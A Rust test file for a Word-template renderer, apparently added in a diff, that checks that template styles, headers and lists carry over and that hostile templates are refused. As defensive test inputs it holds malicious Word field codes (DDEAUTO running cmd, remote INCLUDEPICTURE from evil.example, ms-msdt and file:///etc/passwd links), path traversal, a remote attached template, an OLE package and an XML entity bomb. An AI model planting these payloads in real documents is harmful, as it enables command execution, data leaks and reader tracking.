@@ -1,0 +1,656 @@
+//! A Word file as a template: what is taken over, what stays behind, and
+//! what a hostile template is refused for.
+
+mod common;
+
+use common::Package;
+use hieratic::picture::solid_png;
+use hieratic::zip::{ZipLimits, ZipWriter, read};
+use hieratic::{Files, Options};
+
+const LETTERHEAD: &str = r##"{"hieratic": 1,
+  "theme": {"body_font": "Georgia", "heading_font": "Arial", "accent1": "#8B1A1A"},
+  "page": {"margin": {"left": "30mm", "right": "20mm", "top": "45mm", "bottom": "30mm"},
+    "header": [{"type": "paragraph", "text": [{"type": "image", "src": "logo.png", "height": "12mm"}, " Muster & Söhne"]}],
+    "first_header": [{"type": "paragraph", "text": [{"type": "image", "src": "logo.png", "height": "20mm"}]}],
+    "footer": [{"type": "paragraph", "text": ["Page ", {"type": "page_number"}, " · ",
+        {"type": "link", "to": "https://example.org/", "text": "example.org"}]}]},
+  "styles": {"Firmenhinweis": {"color": "accent1", "bold": true},
+             "heading1": {"color": "accent1", "size": "20pt"}},
+  "content": [{"type": "paragraph", "text": "The text of the template stays behind."},
+              {"type": "enum", "items": ["one", "two"]}]}"##;
+
+fn letterhead() -> Vec<u8> {
+    let mut files = Files::new();
+    files.insert("logo.png", solid_png(200, 100, [10, 90, 160, 255]));
+    let options = Options {
+        files,
+        ..Options::default()
+    };
+    hieratic::render(LETTERHEAD.as_bytes(), &options).unwrap_or_else(|e| panic!("{e}"))
+}
+
+/// A copy of an archive with some parts changed, added or, where the
+/// change gives nothing back, left out.
+fn changed(archive: &[u8], change: impl Fn(&str, &str) -> Option<String>) -> Vec<u8> {
+    let mut zip = ZipWriter::new();
+    for entry in read(archive, ZipLimits::default()).unwrap() {
+        match std::str::from_utf8(&entry.data) {
+            Ok(text) => {
+                if let Some(text) = change(&entry.name, text) {
+                    zip.add(&entry.name, text.as_bytes()).unwrap();
+                }
+            }
+            Err(_) => zip.add(&entry.name, &entry.data).unwrap(),
+        }
+    }
+    zip.finish().unwrap()
+}
+
+fn options(template: Vec<u8>) -> Options {
+    let mut files = Files::new();
+    files.insert("brief", template);
+    files.insert("logo.png", solid_png(20, 10, [0, 0, 0, 255]));
+    Options {
+        files,
+        ..Options::default()
+    }
+}
+
+fn render_on(template: Vec<u8>, rest: &str) -> Package {
+    let json = format!(r#"{{"hieratic": 1, "template": "brief", {rest}}}"#);
+    let bytes =
+        hieratic::render(json.as_bytes(), &options(template)).unwrap_or_else(|e| panic!("{e}"));
+    let p = Package::open(&bytes);
+    p.assert_sound();
+    p
+}
+
+fn problems_on(template: Vec<u8>, rest: &str) -> Vec<String> {
+    let json = format!(r#"{{"hieratic": 1, "template": "brief", {rest}}}"#);
+    match hieratic::render(json.as_bytes(), &options(template)) {
+        Ok(_) => Vec::new(),
+        Err(e) => e.problems().iter().map(ToString::to_string).collect(),
+    }
+}
+
+fn one_problem(template: Vec<u8>, rest: &str, piece: &str) {
+    let found = problems_on(template, rest);
+    assert!(
+        found.len() == 1 && found[0].contains(piece),
+        "expected only \"{piece}\" in {found:?}"
+    );
+}
+
+const CONTENT: &str = r#""content": [{"type": "paragraph", "text": "new"}]"#;
+
+#[test]
+fn a_template_brings_its_looks() {
+    let p = render_on(
+        letterhead(),
+        r#""lang": "de-DE", "content": [
+            {"type": "heading", "level": 1, "text": "Offer"},
+            {"type": "paragraph", "style": "Firmenhinweis", "text": "In a style of the template."},
+            {"type": "list", "items": ["a", "b"]},
+            {"type": "enum", "items": ["c", "d"]},
+            {"type": "pagebreak"},
+            {"type": "paragraph", "text": ["Note", {"type": "footnote", "content": "below"}]}]"#,
+    );
+    // The text of the template is not the text of the document.
+    assert!(!p.text().contains("stays behind"), "{}", p.text());
+    assert!(p.text().contains("In a style of the template."));
+    // Its style is used under the identifier it has there.
+    let styles = p.xml("word/styles.xml");
+    let own: Vec<&str> = styles
+        .descendants("w:style")
+        .into_iter()
+        .filter(|s| s.child("w:name").and_then(|n| n.attr("w:val")) == Some("Firmenhinweis"))
+        .filter_map(|s| s.attr("w:styleId"))
+        .collect();
+    assert_eq!(own.len(), 1, "{own:?}");
+    let document = p.document();
+    assert!(
+        document
+            .descendants("w:pStyle")
+            .iter()
+            .any(|s| s.attr("w:val") == Some(own[0]))
+    );
+    // No identifier of a style twice.
+    let mut ids = std::collections::BTreeSet::new();
+    for style in styles.descendants("w:style") {
+        assert!(ids.insert(style.attr("w:styleId").unwrap().to_owned()));
+    }
+    // The language of the document is set in the defaults of the template.
+    let lang = &styles.descendants("w:docDefaults")[0].descendants("w:lang")[0];
+    assert_eq!(lang.attr("w:val"), Some("de-DE"));
+    // Page, theme and fonts.
+    let sect = document.descendants("w:sectPr");
+    let margins = &sect.last().unwrap().descendants("w:pgMar")[0];
+    assert_eq!(margins.attr("w:left"), Some("1701"));
+    assert_eq!(margins.attr("w:top"), Some("2551"));
+    assert!(!sect.last().unwrap().descendants("w:titlePg").is_empty());
+    let theme = String::from_utf8(p.parts["word/theme/theme1.xml"].clone()).unwrap();
+    assert!(
+        theme.contains("Georgia") && theme.contains("8B1A1A"),
+        "{theme}"
+    );
+    // Headers and the footer with their picture and their link.
+    let headers: Vec<&String> = p
+        .parts
+        .keys()
+        .filter(|n| n.starts_with("word/header") && n.ends_with(".xml"))
+        .collect();
+    assert_eq!(headers.len(), 2);
+    assert!(p.parts.contains_key("word/media/template1.png"));
+    assert!(!p.parts.keys().any(|n| n.starts_with("word/media/image")));
+    let footer = String::from_utf8(p.parts["word/_rels/footer1.xml.rels"].clone()).unwrap();
+    assert!(footer.contains("https://example.org/") && footer.contains("External"));
+    assert!(p.text().contains("Offer"));
+    // The lists of the document get numbers behind those of the template.
+    let numbering = p.xml("word/numbering.xml");
+    let mut shapes = std::collections::BTreeSet::new();
+    for shape in numbering.descendants("w:abstractNum") {
+        assert!(shapes.insert(shape.attr("w:abstractNumId").unwrap().to_owned()));
+    }
+    let mut lists = std::collections::BTreeSet::new();
+    for list in numbering.elements().filter(|e| e.name == "w:num") {
+        assert!(lists.insert(list.attr("w:numId").unwrap().to_owned()));
+        let shape = list.descendants("w:abstractNumId")[0]
+            .attr("w:val")
+            .unwrap();
+        assert!(shapes.contains(shape), "{shape}");
+    }
+    assert!(lists.len() >= 3, "{lists:?}");
+    for used in document.descendants("w:numId") {
+        assert!(lists.contains(used.attr("w:val").unwrap()));
+    }
+    // Word wants every definition before the first list.
+    let names: Vec<&str> = numbering.elements().map(|e| e.name.as_str()).collect();
+    let first_list = names.iter().position(|n| *n == "w:num").unwrap();
+    assert!(names[first_list..].iter().all(|n| *n != "w:abstractNum"));
+}
+
+#[test]
+fn the_same_input_gives_the_same_file() {
+    let a = hieratic::render(
+        format!(r#"{{"hieratic": 1, "template": "brief", {CONTENT}}}"#).as_bytes(),
+        &options(letterhead()),
+    )
+    .unwrap();
+    let b = hieratic::render(
+        format!(r#"{{"hieratic": 1, "template": "brief", {CONTENT}}}"#).as_bytes(),
+        &options(letterhead()),
+    )
+    .unwrap();
+    assert_eq!(a, b);
+}
+
+#[test]
+fn a_watermark_is_set_into_the_headers_of_the_template() {
+    let p = render_on(
+        letterhead(),
+        r#""page": {"watermark": "DRAFT"}, "content": [
+            {"type": "paragraph", "text": "a"},
+            {"type": "section", "page": {"watermark": false}, "content": [{"type": "paragraph", "text": "b"}]}]"#,
+    );
+    let mut with = 0;
+    let mut without = 0;
+    let mut ids = std::collections::BTreeSet::new();
+    for (name, _) in p
+        .parts
+        .iter()
+        .filter(|(n, _)| n.starts_with("word/header") && n.ends_with(".xml"))
+    {
+        let header = p.xml(name);
+        // The picture of the template is still there.
+        assert!(!header.descendants("wp:inline").is_empty(), "{name}");
+        match header.descendants("v:shape").first() {
+            Some(shape) => {
+                with += 1;
+                assert!(ids.insert(shape.attr("o:spid").unwrap().to_owned()));
+            }
+            None => without += 1,
+        }
+    }
+    assert_eq!((with, without), (2, 1));
+}
+
+#[test]
+fn what_the_document_says_comes_before_the_template() {
+    let p = render_on(
+        letterhead(),
+        r#""page": {"paper": "letter", "header": [{"type": "paragraph", "text": "Own header"}]},
+           "styles": {"Hinweis rot": {"extends": "Firmenhinweis", "italic": true}},
+           "content": [{"type": "paragraph", "style": "Hinweis rot", "text": "x"}]"#,
+    );
+    let document = p.document();
+    let sect = *document.descendants("w:sectPr").last().unwrap();
+    assert_eq!(sect.descendants("w:pgSz")[0].attr("w:w"), Some("12240"));
+    // The margins are still those of the template.
+    assert_eq!(sect.descendants("w:pgMar")[0].attr("w:left"), Some("1701"));
+    let own = p
+        .parts
+        .keys()
+        .filter(|n| n.starts_with("word/header") && n.ends_with(".xml"))
+        .filter(|n| common::text_of(&p.xml(n)).contains("Own header"))
+        .count();
+    assert_eq!(own, 1);
+    let styles = p.xml("word/styles.xml");
+    let new = styles
+        .descendants("w:style")
+        .into_iter()
+        .find(|s| s.child("w:name").and_then(|n| n.attr("w:val")) == Some("Hinweis rot"))
+        .expect("the new style");
+    let base = new.child("w:basedOn").unwrap().attr("w:val").unwrap();
+    assert!(
+        styles
+            .descendants("w:style")
+            .iter()
+            .any(|s| s.attr("w:styleId") == Some(base)
+                && s.child("w:name").and_then(|n| n.attr("w:val")) == Some("Firmenhinweis"))
+    );
+}
+
+#[test]
+fn the_looks_stay_those_of_the_template() {
+    let t = letterhead;
+    one_problem(
+        t(),
+        &format!(r#""theme": {{"accent1": "red"}}, {CONTENT}"#),
+        "come from the template",
+    );
+    one_problem(
+        t(),
+        &format!(r#""font": "Arial", {CONTENT}"#),
+        "comes from the template",
+    );
+    one_problem(
+        t(),
+        &format!(r#""justify": true, {CONTENT}"#),
+        "comes from the template",
+    );
+    one_problem(
+        t(),
+        &format!(r#""styles": {{"heading1": {{"bold": true}}}}, {CONTENT}"#),
+        "has the style \"heading1\" already",
+    );
+    one_problem(
+        t(),
+        &format!(r#""styles": {{"heading": {{"numbering": "1.1"}}}}, {CONTENT}"#),
+        "several styles of the template",
+    );
+    one_problem(
+        t(),
+        &format!(r#""styles": {{"firmenhinweis": {{"bold": true}}}}, {CONTENT}"#),
+        "has the style \"firmenhinweis\" already",
+    );
+    one_problem(
+        t(),
+        r#""content": [{"type": "paragraph", "style": "Firmenhinweiss", "text": "x"}]"#,
+        "Firmenhinweis",
+    );
+    assert!(problems_on(t(), &format!(r#""lang": "de-DE", {CONTENT}"#)).is_empty());
+}
+
+#[test]
+fn a_template_that_cannot_be_read_is_one_problem() {
+    let content = r#""content": [{"type": "paragraph", "style": "Firmenhinweis", "text": "x"}]"#;
+    let json = format!(r#"{{"hieratic": 1, "template": "other", {content}}}"#);
+    let found: Vec<String> = hieratic::render(json.as_bytes(), &options(letterhead()))
+        .unwrap_err()
+        .problems()
+        .iter()
+        .map(ToString::to_string)
+        .collect();
+    assert!(
+        found.len() == 1 && found[0].contains("no file named \"other\""),
+        "{found:?}"
+    );
+    one_problem(b"not a zip at all".to_vec(), content, "cannot be read");
+    one_problem(
+        [&[0xD0u8, 0xCF, 0x11, 0xE0][..], &[0; 600]].concat(),
+        content,
+        "old Word file",
+    );
+    one_problem(solid_png(4, 4, [0, 0, 0, 255]), content, "cannot be read");
+    // An archive that is no Word file.
+    let mut zip = ZipWriter::new();
+    zip.add("hello.txt", b"hello").unwrap();
+    one_problem(zip.finish().unwrap(), content, "not a Word document");
+    let json = r#"{"hieratic": 1, "template": 7, "content": []}"#;
+    let found = hieratic::render(json.as_bytes(), &options(letterhead())).unwrap_err();
+    assert_eq!(found.problems().len(), 1);
+}
+
+/// The letterhead with something put into its usual header.
+fn header_with(xml: &str) -> Vec<u8> {
+    changed(&letterhead(), |name, text| {
+        Some(
+            if name == "word/header1.xml" || name == "word/header2.xml" {
+                text.replacen("<w:p>", &format!("<w:p>{xml}</w:p><w:p>"), 1)
+            } else {
+                text.to_owned()
+            },
+        )
+    })
+}
+
+fn field(code: &str) -> String {
+    format!(
+        r#"<w:r><w:fldChar w:fldCharType="begin"/></w:r><w:r><w:instrText xml:space="preserve">{code}</w:instrText></w:r><w:r><w:fldChar w:fldCharType="separate"/></w:r><w:r><w:t>x</w:t></w:r><w:r><w:fldChar w:fldCharType="end"/></w:r>"#
+    )
+}
+
+#[test]
+fn fields_that_load_or_run_are_refused() {
+    for code in [
+        r#" INCLUDETEXT "\\\\server\\share\\x.docx" "#,
+        r#" INCLUDEPICTURE "http://evil.example/x.png" \d "#,
+        r#" DDEAUTO cmd "/c calc" "#,
+        r#" LINK Excel.Sheet.8 "C:\\x.xls" "#,
+        r#" MACROBUTTON AutoOpen click "#,
+        r#" HYPERLINK "file:///etc/passwd" "#,
+        r#" HYPERLINK "javascript:alert(1)" "#,
+        r#" HYPERLINK \l "here" "\\\\server\\share" "#,
+        r#" hyperlink ms-msdt:/id "#,
+        r#" FILLIN "Your password?" "#,
+        r#" DATABASE \d "C:\\x.mdb" "#,
+    ] {
+        let found = problems_on(header_with(&field(code)), CONTENT);
+        assert_eq!(found.len(), 1, "{code}: {found:?}");
+        assert!(found[0].starts_with("/template: "), "{found:?}");
+    }
+    // The code cut into pieces, and written the short way.
+    let cut = r#"<w:r><w:fldChar w:fldCharType="begin"/></w:r><w:r><w:instrText> INCLUDE</w:instrText></w:r><w:r><w:instrText>TEXT "x" </w:instrText></w:r><w:r><w:fldChar w:fldCharType="end"/></w:r>"#;
+    assert_eq!(problems_on(header_with(cut), CONTENT).len(), 1);
+    let short = r#"<w:fldSimple w:instr=" INCLUDETEXT &quot;x&quot; "><w:r><w:t>x</w:t></w:r></w:fldSimple>"#;
+    assert_eq!(problems_on(header_with(short), CONTENT).len(), 1);
+    // A name made up by a field inside.
+    let nested = format!(
+        r#"<w:r><w:fldChar w:fldCharType="begin"/></w:r>{}<w:r><w:instrText> "x" </w:instrText></w:r><w:r><w:fldChar w:fldCharType="end"/></w:r>"#,
+        field(r#" QUOTE "INCLUDETEXT" "#)
+    );
+    let found = problems_on(header_with(&nested), CONTENT);
+    assert!(
+        found.len() == 1 && found[0].contains("worked out by another field"),
+        "{found:?}"
+    );
+    // A field that never ends.
+    let open = r#"<w:r><w:fldChar w:fldCharType="begin"/></w:r><w:r><w:instrText> DDE x </w:instrText></w:r>"#;
+    assert_eq!(problems_on(header_with(open), CONTENT).len(), 1);
+    // Fields that only show something stay.
+    for code in [
+        " PAGE ",
+        " NUMPAGES \\* Arabic ",
+        r#" DATE \@ "d MMMM yyyy" "#,
+        r#" HYPERLINK "https://example.org/a?b=c" \o "tip" "#,
+        r#" HYPERLINK \l "bookmark" "#,
+        r#" STYLEREF "heading 1" "#,
+        " = 2 + 2 ",
+    ] {
+        let found = problems_on(header_with(&field(code)), CONTENT);
+        assert!(found.is_empty(), "{code}: {found:?}");
+    }
+    let inner = format!(
+        r#"<w:r><w:fldChar w:fldCharType="begin"/></w:r><w:r><w:instrText> IF </w:instrText></w:r>{}<w:r><w:instrText> = 1 "a" "b" </w:instrText></w:r><w:r><w:fldChar w:fldCharType="end"/></w:r>"#,
+        field(" PAGE ")
+    );
+    assert!(problems_on(header_with(&inner), CONTENT).is_empty());
+}
+
+#[test]
+fn nothing_reaches_outside_the_file() {
+    // A picture that is loaded from the net.
+    let linked = changed(&letterhead(), |name, text| {
+        Some(if name == "word/_rels/header1.xml.rels" {
+            text.replace(
+                r#"Target="media/image1.png""#,
+                r#"Target="http://evil.example/track.png" TargetMode="External""#,
+            )
+        } else {
+            text.to_owned()
+        })
+    });
+    let found = problems_on(linked, CONTENT);
+    assert!(
+        found.len() == 1 && found[0].contains("outside the file"),
+        "{found:?}"
+    );
+    // Something that is no picture.
+    let object = changed(&letterhead(), |name, text| {
+        Some(if name == "word/_rels/header1.xml.rels" {
+            text.replace("relationships/image", "relationships/oleObject")
+        } else {
+            text.to_owned()
+        })
+    });
+    let found = problems_on(object, CONTENT);
+    assert!(
+        found.len() == 1 && found[0].contains("other than text and pictures"),
+        "{found:?}"
+    );
+    // A link to a file on the reader's machine.
+    let local = changed(&letterhead(), |name, text| {
+        Some(if name == "word/_rels/footer1.xml.rels" {
+            text.replace(
+                "https://example.org/",
+                "file:///C:/Windows/System32/calc.exe",
+            )
+        } else {
+            text.to_owned()
+        })
+    });
+    let found = problems_on(local, CONTENT);
+    assert!(
+        found.len() == 1 && found[0].contains("not a web address"),
+        "{found:?}"
+    );
+    // A picture that points out of the archive, or at nothing.
+    for target in [
+        "../../../etc/passwd",
+        "media/none.png",
+        "/word/document.xml",
+    ] {
+        let astray = changed(&letterhead(), |name, text| {
+            Some(if name == "word/_rels/header1.xml.rels" {
+                text.replace("media/image1.png", target)
+            } else {
+                text.to_owned()
+            })
+        });
+        let found = problems_on(astray, CONTENT);
+        assert_eq!(found.len(), 1, "{target}: {found:?}");
+    }
+    // An old drawing with an address of its own.
+    for drawing in [
+        r#"<w:r><w:pict><v:shape id="x" style="width:10pt;height:10pt"><v:imagedata src="http://evil.example/x.png"/></v:shape></w:pict></w:r>"#,
+        r#"<w:r><w:pict><v:shape id="x" href="file:///etc/passwd" style="width:10pt;height:10pt"/></w:pict></w:r>"#,
+        r#"<w:r><w:pict><v:shape id="x" style="width:10pt;height:10pt"><v:imagedata o:href="\\server\share\x.png"/></v:shape></w:pict></w:r>"#,
+        r#"<w:r><w:object><o:OLEObject Type="Embed" ProgID="Package"/></w:object></w:r>"#,
+    ] {
+        let found = problems_on(header_with(drawing), CONTENT);
+        assert_eq!(found.len(), 1, "{drawing}: {found:?}");
+    }
+    // A reference to a relationship the part does not have.
+    let dangling = r#"<w:r><w:pict><v:shape id="x" style="width:10pt;height:10pt"><v:imagedata r:id="rId99"/></v:shape></w:pict></w:r>"#;
+    assert_eq!(problems_on(header_with(dangling), CONTENT).len(), 1);
+}
+
+#[test]
+fn settings_that_name_files_or_people_stay_behind() {
+    let template = changed(&letterhead(), |name, text| {
+        Some(match name {
+            "word/settings.xml" => text.replacen(
+                "<w:defaultTabStop",
+                r#"<w:attachedTemplate r:id="rId1" xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships"/><w:documentProtection w:edit="readOnly" w:enforcement="1"/><w:defaultTabStop"#,
+                1,
+            )
+            .replace(r#"<w:defaultTabStop w:val="720"/>"#, r#"<w:defaultTabStop w:val="567"/><w:autoHyphenation/><w:docVars><w:docVar w:name="secret" w:val="x"/></w:docVars><w:rsids><w:rsidRoot w:val="00AA11BB"/></w:rsids>"#),
+            _ => text.to_owned(),
+        })
+    });
+    // The relationship of the settings points at a file on a server.
+    let mut zip = ZipWriter::new();
+    for entry in read(&template, ZipLimits::default()).unwrap() {
+        zip.add(&entry.name, &entry.data).unwrap();
+    }
+    zip.add(
+        "word/_rels/settings.xml.rels",
+        br#"<?xml version="1.0"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="\\server\share\evil.dotm" TargetMode="External"/></Relationships>"#,
+    )
+    .unwrap();
+    let p = render_on(zip.finish().unwrap(), CONTENT);
+    let settings = String::from_utf8(p.parts["word/settings.xml"].clone()).unwrap();
+    for gone in [
+        "attachedTemplate",
+        "docVar",
+        "rsid",
+        "documentProtection",
+        "server",
+    ] {
+        assert!(!settings.contains(gone), "{gone}: {settings}");
+    }
+    assert!(
+        settings.contains(r#"<w:defaultTabStop w:val="567"/>"#),
+        "{settings}"
+    );
+    assert!(settings.contains("<w:autoHyphenation/>"), "{settings}");
+    assert!(!p.parts.contains_key("word/_rels/settings.xml.rels"));
+    assert!(
+        !p.parts
+            .keys()
+            .any(|n| n.contains("vba") || n.contains("customXml"))
+    );
+}
+
+#[test]
+fn styles_are_known_by_the_name_word_gives_them() {
+    // A German Word names the identifiers in German; the names stay.
+    let german = changed(&letterhead(), |name, text| {
+        Some(match name {
+            "word/styles.xml" => text
+                .replace(r#"w:styleId="Heading1""#, r#"w:styleId="berschrift1""#)
+                .replace(r#"w:val="Heading1""#, r#"w:val="berschrift1""#)
+                .replace(r#"w:styleId="Normal""#, r#"w:styleId="Standard""#)
+                .replace(r#"w:val="Normal""#, r#"w:val="Standard""#)
+                .replace(
+                    r#"<w:name w:val="Standard"/>"#,
+                    r#"<w:name w:val="Normal"/>"#,
+                )
+                .replace(
+                    r#"w:styleId="TableNormal""#,
+                    r#"w:styleId="NormaleTabelle""#,
+                )
+                .replace(r#"w:val="TableNormal""#, r#"w:val="NormaleTabelle""#),
+            _ => text.to_owned(),
+        })
+    });
+    let p = render_on(
+        german,
+        r#""content": [{"type": "heading", "level": 1, "text": "Titel"},
+                       {"type": "table", "rows": [["a"]]}]"#,
+    );
+    let styles = p.xml("word/styles.xml");
+    let named = |id: &str| -> Vec<String> {
+        styles
+            .descendants("w:style")
+            .into_iter()
+            .filter(|s| s.attr("w:styleId") == Some(id))
+            .filter_map(|s| Some(s.child("w:name")?.attr("w:val")?.to_owned()))
+            .collect()
+    };
+    assert_eq!(named("Heading1"), ["heading 1"]);
+    assert_eq!(named("Normal"), ["Normal"]);
+    assert_eq!(named("TableNormal"), ["Normal Table"]);
+    assert!(
+        named("berschrift1").is_empty() && named("Standard").is_empty(),
+        "{:?} {:?}",
+        named("berschrift1"),
+        named("Standard")
+    );
+    // The colour the template gave its heading is still there.
+    let heading = styles
+        .descendants("w:style")
+        .into_iter()
+        .find(|s| s.attr("w:styleId") == Some("Heading1"))
+        .unwrap();
+    assert_eq!(
+        heading.child("w:basedOn").unwrap().attr("w:val"),
+        Some("Normal")
+    );
+    assert_eq!(heading.descendants("w:sz")[0].attr("w:val"), Some("40"));
+}
+
+#[test]
+fn files_written_another_way_are_told_so() {
+    let strict = changed(&letterhead(), |name, text| {
+        Some(if name == "word/styles.xml" {
+            text.replace(
+                "http://schemas.openxmlformats.org/wordprocessingml/2006/main",
+                "http://purl.oclc.org/ooxml/wordprocessingml/main",
+            )
+        } else {
+            text.to_owned()
+        })
+    });
+    let found = problems_on(strict, CONTENT);
+    assert!(
+        found.len() == 1 && found[0].contains("Strict Open XML"),
+        "{found:?}"
+    );
+    let prefixed = changed(&letterhead(), |name, text| {
+        Some(if name == "word/styles.xml" {
+            text.replace("w:", "ns0:")
+        } else {
+            text.to_owned()
+        })
+    });
+    let found = problems_on(prefixed, CONTENT);
+    assert!(
+        found.len() == 1 && found[0].contains("save it again"),
+        "{found:?}"
+    );
+    // Broken XML, and an entity that grows.
+    let broken = changed(&letterhead(), |name, text| {
+        Some(if name == "word/styles.xml" {
+            text.replace("</w:styles>", "")
+        } else {
+            text.to_owned()
+        })
+    });
+    assert_eq!(problems_on(broken, CONTENT).len(), 1);
+    let bomb = changed(&letterhead(), |name, text| {
+        Some(if name == "word/header1.xml" {
+            text.replacen(
+                "<w:hdr",
+                r#"<!DOCTYPE x [<!ENTITY a "aaaaaaaaaa"><!ENTITY b "&a;&a;&a;&a;&a;&a;&a;&a;">]><w:hdr"#,
+                1,
+            )
+        } else {
+            text.to_owned()
+        })
+    });
+    assert_eq!(problems_on(bomb, CONTENT).len(), 1);
+    // A template without styles, lists or headers is still a template.
+    let bare = changed(&letterhead(), |name, text| {
+        match name {
+            "word/styles.xml" | "word/numbering.xml" | "word/settings.xml" | "word/fontTable.xml" => None,
+            n if n.starts_with("word/header") || n.starts_with("word/footer") || n.starts_with("word/theme") => None,
+            "word/_rels/document.xml.rels" => Some(
+                r#"<?xml version="1.0"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"/>"#.to_owned(),
+            ),
+            "word/document.xml" => Some(
+                r#"<?xml version="1.0"?><w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body><w:p/><w:sectPr><w:pgSz w:w="12240" w:h="15840"/></w:sectPr></w:body></w:document>"#.to_owned(),
+            ),
+            _ => Some(text.to_owned()),
+        }
+    });
+    let p = render_on(
+        bare,
+        r#""content": [{"type": "heading", "level": 1, "text": "T"}, {"type": "list", "items": ["a"]}]"#,
+    );
+    assert_eq!(
+        p.document().descendants("w:pgSz")[0].attr("w:w"),
+        Some("12240")
+    );
+}
